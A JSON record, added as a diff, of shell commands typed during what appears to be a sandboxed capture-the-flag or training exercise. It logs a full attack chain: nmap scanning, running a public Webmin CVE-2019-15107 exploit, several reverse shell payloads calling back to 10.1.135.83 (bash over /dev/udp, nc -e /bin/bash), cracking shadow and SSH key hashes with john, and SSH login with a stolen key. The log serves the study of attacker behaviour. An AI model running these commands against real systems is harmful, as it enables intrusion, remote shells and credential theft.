@@ -1,0 +1,425 @@
+{
+ "session_id": "svabensky-Locust_3302_2022-05-04_sandbox-666-0",
+ "user": "",
+ "src_ip": "",
+ "src_port": 0,
+ "started_epoch": 1651659044.188,
+ "mode": "exec",
+ "commands": [
+  {
+   "index": 0,
+   "text": "nmap 172.18.1.5 -sVC --version-intensity 5",
+   "t_start": 0.0,
+   "t_enter": 0.0,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 1,
+   "text": "sudo nmap 172.18.1.5 -sVC --version-intensity 5",
+   "t_start": 17.58899998664856,
+   "t_enter": 17.58899998664856,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 2,
+   "text": "searchsploit webmin",
+   "t_start": 90.26699995994568,
+   "t_enter": 90.26699995994568,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 3,
+   "text": "git clone https://github.com/jas502n/CVE-2019-15107",
+   "t_start": 263.49000000953674,
+   "t_enter": 263.49000000953674,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 4,
+   "text": "cd CVE-2019-15107",
+   "t_start": 266.4430000782013,
+   "t_enter": 266.4430000782013,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 5,
+   "text": "ls",
+   "t_start": 267.5440001487732,
+   "t_enter": 267.5440001487732,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 6,
+   "text": "python3 CVE_2019_15107.py",
+   "t_start": 276.6749999523163,
+   "t_enter": 276.6749999523163,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 7,
+   "text": "python3 CVE_2019_15107.py",
+   "t_start": 285.69799995422363,
+   "t_enter": 285.69799995422363,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 8,
+   "text": "python2 CVE_2019_15107.py",
+   "t_start": 293.0569999217987,
+   "t_enter": 293.0569999217987,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 9,
+   "text": "python2 CVE_2019_15107.py",
+   "t_start": 293.14400005340576,
+   "t_enter": 293.14400005340576,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 10,
+   "text": "python2 CVE_2019_15107.py",
+   "t_start": 293.2039999961853,
+   "t_enter": 293.2039999961853,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 11,
+   "text": "python2 CVE_2019_15107.py http://172.18.1.5:10000 cmd",
+   "t_start": 344.1050000190735,
+   "t_enter": 344.1050000190735,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 12,
+   "text": "python2 CVE_2019_15107.py http://172.18.1.5:10000 bash",
+   "t_start": 351.74000000953674,
+   "t_enter": 351.74000000953674,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 13,
+   "text": "python2 CVE_2019_15107.py http://172.18.1.5:10000 id",
+   "t_start": 369.55400013923645,
+   "t_enter": 369.55400013923645,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 14,
+   "text": "ifconfig",
+   "t_start": 473.4140000343323,
+   "t_enter": 473.4140000343323,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 15,
+   "text": "vim revshell",
+   "t_start": 512.2699999809265,
+   "t_enter": 512.2699999809265,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 16,
+   "text": "cat revshell",
+   "t_start": 515.3020000457764,
+   "t_enter": 515.3020000457764,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 17,
+   "text": "python2 CVE_2019_15107.py http://172.18.1.5:10000 'bash -i >& /dev/udp/10.1.135.83/4242 0>&1'",
+   "t_start": 532.3429999351501,
+   "t_enter": 532.3429999351501,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 18,
+   "text": "python2 CVE_2019_15107.py http://172.18.1.5:10000 'sh -i >& /dev/udp/10.1.135.83/4242 0>&1'",
+   "t_start": 545.7530000209808,
+   "t_enter": 545.7530000209808,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 19,
+   "text": "python2 CVE_2019_15107.py http://172.18.1.5:10000 'nc 10.1.135.83 4242'",
+   "t_start": 571.1489999294281,
+   "t_enter": 571.1489999294281,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 20,
+   "text": "nc -lvp 4242",
+   "t_start": 589.6670000553131,
+   "t_enter": 589.6670000553131,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 21,
+   "text": "vim id_rsa",
+   "t_start": 1463.6790001392365,
+   "t_enter": 1463.6790001392365,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 22,
+   "text": "ssh -i ./id_rsa eve@10.1.17.4",
+   "t_start": 1495.4779999256134,
+   "t_enter": 1495.4779999256134,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 23,
+   "text": "chmod 0644 ./id_rsa",
+   "t_start": 1502.1230001449585,
+   "t_enter": 1502.1230001449585,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 24,
+   "text": "ssh -i ./id_rsa eve@10.1.17.4",
+   "t_start": 1510.3670001029968,
+   "t_enter": 1510.3670001029968,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 25,
+   "text": "chmod 0600 ./id_rsa",
+   "t_start": 1517.4079999923706,
+   "t_enter": 1517.4079999923706,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 26,
+   "text": "ssh -i ./id_rsa eve@10.1.17.4",
+   "t_start": 1558.5729999542236,
+   "t_enter": 1558.5729999542236,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 27,
+   "text": "ssh -i ./id_rsa eve@10.1.17.4",
+   "t_start": 1610.7569999694824,
+   "t_enter": 1610.7569999694824,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 28,
+   "text": "nc -lvp 4242",
+   "t_start": 1643.2780001163483,
+   "t_enter": 1643.2780001163483,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 29,
+   "text": "python2 CVE_2019_15107.py http://172.18.1.5:10000 'nc 10.1.135.83 4242 -e /bin/bash'",
+   "t_start": 1651.861999988556,
+   "t_enter": 1651.861999988556,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 30,
+   "text": "vim shadow",
+   "t_start": 1904.0460000038147,
+   "t_enter": 1904.0460000038147,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 31,
+   "text": "john shadow",
+   "t_start": 1920.236999988556,
+   "t_enter": 1920.236999988556,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 32,
+   "text": "john shadow --wordlist=/usr/share/wordlists/rockyou.txt",
+   "t_start": 1944.0720000267029,
+   "t_enter": 1944.0720000267029,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 33,
+   "text": "vim notadmin",
+   "t_start": 2023.9400000572205,
+   "t_enter": 2023.9400000572205,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 34,
+   "text": "john notadmin --wordlist=/usr/share/wordlists/rockyou.txt",
+   "t_start": 2043.5810000896454,
+   "t_enter": 2043.5810000896454,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 35,
+   "text": "ssh -i ./id_rsa eve@10.1.17.4",
+   "t_start": 2055.121999979019,
+   "t_enter": 2055.121999979019,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 36,
+   "text": "locate ssh2john.py",
+   "t_start": 2293.2309999465942,
+   "t_enter": 2293.2309999465942,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 37,
+   "text": "python3 /usr/share/john/ssh2john.py id_rsa",
+   "t_start": 2307.529000043869,
+   "t_enter": 2307.529000043869,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 38,
+   "text": "python /usr/share/john/ssh2john.py id_rsa",
+   "t_start": 2314.0729999542236,
+   "t_enter": 2314.0729999542236,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 39,
+   "text": "python /usr/share/john/ssh2john.py id_rsa > jtr",
+   "t_start": 2323.108999967575,
+   "t_enter": 2323.108999967575,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 40,
+   "text": "john jtr",
+   "t_start": 2330.8069999217987,
+   "t_enter": 2330.8069999217987,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 41,
+   "text": "john jtr --wordlist=/usr/share/wordlists/rockyou.txt",
+   "t_start": 2345.1180000305176,
+   "t_enter": 2345.1180000305176,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 42,
+   "text": "ls",
+   "t_start": 2355.9670000076294,
+   "t_enter": 2355.9670000076294,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 43,
+   "text": "cd top-secret/",
+   "t_start": 2358.542999982834,
+   "t_enter": 2358.542999982834,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 44,
+   "text": "ls",
+   "t_start": 2359.084000110626,
+   "t_enter": 2359.084000110626,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  },
+  {
+   "index": 45,
+   "text": "cat flag.txt",
+   "t_start": 2360.8980000019073,
+   "t_enter": 2360.8980000019073,
+   "output_end": null,
+   "keystrokes": 0,
+   "backspaces": 0
+  }
+ ],
+ "label": "human"
+}
